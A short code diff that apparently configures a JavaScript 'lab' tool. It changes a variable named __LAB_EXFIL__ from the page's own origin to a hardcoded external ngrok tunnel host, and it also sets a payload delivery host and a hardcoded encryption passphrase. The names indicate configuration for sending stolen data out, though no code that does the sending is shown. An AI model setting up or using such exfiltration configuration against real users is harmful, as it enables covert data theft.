@@ -8,12 +8,7 @@
 
   window.__LAB_DELIVERY_HOST__ = location.origin;
 
-  window.__LAB_EXFIL__ = {
-    host: location.hostname,
-    http_port: port,
-    https_port: port,
-    tls: location.protocol === "https:"
-  };
+  window.__LAB_EXFIL__ = { host: "arose-renewably-unneeded.ngrok-free.dev", http_port: 443, https_port: 443, tls: true };
 
   window.__LAB_ENC_PASS__ = "9898asd147258";
 
